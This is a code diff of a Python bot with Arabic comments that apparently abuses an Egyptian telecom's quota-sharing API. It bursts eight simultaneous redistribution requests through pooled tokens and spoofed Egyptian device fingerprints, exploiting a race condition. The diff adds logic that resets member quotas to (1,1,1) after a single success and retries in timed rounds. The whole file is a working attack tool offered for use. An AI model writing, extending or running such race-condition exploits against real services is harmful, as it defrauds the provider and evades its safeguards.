@@ -39,13 +39,16 @@ if not ADMIN_IDS:
 
 print(f"✅ تم تحميل الإعدادات. الآيدي: {ADMIN_IDS}")
 
-WAIT_HALF_MINUTE = 15       # الانتظار بين الجولات عند عدم الوصول للهدف
+WAIT_SINGLE_SUCCESS = 15    # انتظار 15 ثانية عند نجاح رقم واحد
+WAIT_AFTER_RESET_111 = 15   # انتظار 15 ثانية بعد إرجاعه لـ 1 1 1
+WAIT_HALF_MINUTE = 15       # الانتظار بين الجولات العادية
 TOKENS_TARGET = 8           # عدد التوكنات المطلوبة
 NEED_SUCCESS = 2            # الحد الأدنى للنجاح المطلوب في الجولة
 PRE_LAUNCH_WAIT = 5         # العد التنازلي قبل الضربة
 REFRESH_EVERY_ROUNDS = 3    # تجديد التوكنات كل 3 محاولات
 
-RESET_QUOTA = {'mi': '1', 'voice': '1', 'sms': '0'}
+RESET_QUOTA_PRE = {'mi': '1', 'voice': '1', 'sms': '0'}
+RESET_QUOTA_111 = {'mi': '1', 'voice': '1', 'sms': '1'}
 
 # ==================== بصمات أجهزة مصرية ====================
 EGYPT_DEVICE_PROFILES = [
@@ -356,12 +359,12 @@ def build_headers(source_type, token_info, owner):
         cookies = {'GUEST_LANGUAGE_ID': 'ar_EG', 'firstLogin': 'true', 'msisdn': owner, 'countryCode': 'EG'}
         return h, WEB_CG_URL, cookies, "🌐 ويب (مصر)"
 
-# ==================== RESET QUOTA TO (1, 1, 0) IN SAME MILLISECOND ====================
-def reset_members_to_one(owner, members, tokens, stop_event, log):
+# ==================== INSTANT RESET FOR MEMBERS ====================
+def reset_members_burst(owner, members, quota_vals, tokens, stop_event, log, label="تنزيل"):
     if not members:
         return True
 
-    log(f"⚡ تجهيز تنزيل {len(members)} عضو إلى (1م | 1د | 0ر) في نفس الملي ثانية...")
+    log(f"⚡ تجهيز {label} لـ {len(members)} عضو إلى ({quota_vals['mi']}م | {quota_vals['voice']}د | {quota_vals['sms']}ر) في نفس الملي ثانية...")
     prepared_items = []
 
     for idx, member in enumerate(members):
@@ -375,7 +378,7 @@ def reset_members_to_one(owner, members, tokens, stop_event, log):
         headers, url, cookies, platform = build_headers(src, tok_info, owner)
         payload_json = json.dumps(
             build_redistribute_payload(
-                owner, member, RESET_QUOTA['mi'], RESET_QUOTA['voice'], RESET_QUOTA['sms']
+                owner, member, quota_vals['mi'], quota_vals['voice'], quota_vals['sms']
             ),
             separators=(",", ":")
         )
@@ -438,14 +441,14 @@ def reset_members_to_one(owner, members, tokens, stop_event, log):
         log(f"📉 {mark} {r['member']} [{r['platform']}]{code_txt}")
 
     ok_count = sum(1 for r in results if r['ok'])
-    log(f"⚡ انتهى التنزيل الفوري: نجح {ok_count}/{n_shots}.")
+    log(f"⚡ انتهى {label}: نجح {ok_count}/{n_shots}.")
     return not (stop_event and stop_event.is_set())
 
 # ==================== THE 8-SHOT BURST ROUND ====================
 def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
     if len(tokens) < TOKENS_TARGET:
         log("⚠️ مفيش 8 توكنات جاهزة!")
-        return 0
+        return 0, []
 
     log("🛠️ جاري تجهيز الـ 8 طلبات (4 ويب + 4 أبلكيشن)...")
     prepared_items = []
@@ -454,7 +457,7 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         if stop_event and stop_event.is_set():
             for item in prepared_items:
                 item[5].close()
-            return 0
+            return 0, []
         src = 'mobile' if i % 2 == 0 else 'web'
         tok_info = tokens[i]
         member = members[i % len(members)]
@@ -474,12 +477,12 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         if stop_event and stop_event.is_set():
             for item in prepared_items:
                 item[5].close()
-            return 0
+            return 0, []
         log(f"⏱️ {sec}...")
         if not interruptible_sleep(1.0, stop_event, step=0.1):
             for item in prepared_items:
                 item[5].close()
-            return 0
+            return 0, []
 
     log("🚀 إطلاق الـ 8 طلبات الآن في نفس اللحظة!")
 
@@ -525,7 +528,7 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         log(f"{mark} {r['platform']} -> {r['member']}{code_txt}")
 
     log(f"📊 نتيجة الضربة: نجح {len(successes)} من {TOKENS_TARGET} طلبات.")
-    return len(successes)
+    return len(successes), successes
 
 # ==================== ENGINE ====================
 def run_engine(owner, password, members, quota_data, reset_first, view: LiveView, stop_event):
@@ -546,7 +549,7 @@ def run_engine(owner, password, members, quota_data, reset_first, view: LiveView
 
     if reset_first:
         view.set_status("⚡ تنزيل نسبة الأعضاء إلى (1, 1, 0) في نفس الملي ثانية...")
-        if not reset_members_to_one(owner, members, tokens, stop_event, log):
+        if not reset_members_burst(owner, members, RESET_QUOTA_PRE, tokens, stop_event, log, label="تنزيل مبدئي"):
             view.set_status("🛑 *تم الإيقاف*")
             view.finalize('stopped')
             return
@@ -576,7 +579,7 @@ def run_engine(owner, password, members, quota_data, reset_first, view: LiveView
         view.set_status(f"🚀 الجولة #{round_no} قيد التنفيذ (الهدف: {NEED_SUCCESS} نجاح)")
         log(f"▶️ بدء الجولة #{round_no}")
 
-        success_count = launch_8_requests(owner, members, quota_data, tokens, stop_event, log)
+        success_count, successes = launch_8_requests(owner, members, quota_data, tokens, stop_event, log)
 
         if stop_event.is_set():
             break
@@ -586,6 +589,22 @@ def run_engine(owner, password, members, quota_data, reset_first, view: LiveView
             view.set_status(f"✅ *تم تحقيق الهدف ({success_count}/{TOKENS_TARGET}) في الجولة #{round_no}*")
             view.finalize('done')
             return
+
+        if success_count == 1:
+            log(f"1️⃣ نجح رقم واحد فقط — انتظار {WAIT_SINGLE_SUCCESS} ثانية ثم إرجاعه إلى (1, 1, 1)...")
+            view.set_status(f"⏳ انتظار {WAIT_SINGLE_SUCCESS} ثانية قبل الإرجاع لـ (1,1,1)")
+            if not interruptible_sleep(WAIT_SINGLE_SUCCESS, stop_event):
+                break
+
+            succeeded_members = list(dict.fromkeys(s['member'] for s in successes)) or members
+            if not reset_members_burst(owner, succeeded_members, RESET_QUOTA_111, tokens, stop_event, log, label="إرجاع (1,1,1)"):
+                break
+
+            log(f"⏳ انتظار {WAIT_AFTER_RESET_111} ثانية بعد الإرجاع لـ (1, 1, 1) قبل بدء المحاولة التالية...")
+            view.set_status(f"⏳ انتظار {WAIT_AFTER_RESET_111} ثانية قبل الجولة #{round_no + 1}")
+            if not interruptible_sleep(WAIT_AFTER_RESET_111, stop_event):
+                break
+            continue
 
         log(f"⚠️ نجح {success_count} فقط (الأقل المطلوب {NEED_SUCCESS}) — انتظار {WAIT_HALF_MINUTE} ثانية للمحاولة التالية...")
         view.set_status(f"⏳ انتظار {WAIT_HALF_MINUTE} ثانية قبل الجولة #{round_no + 1}")
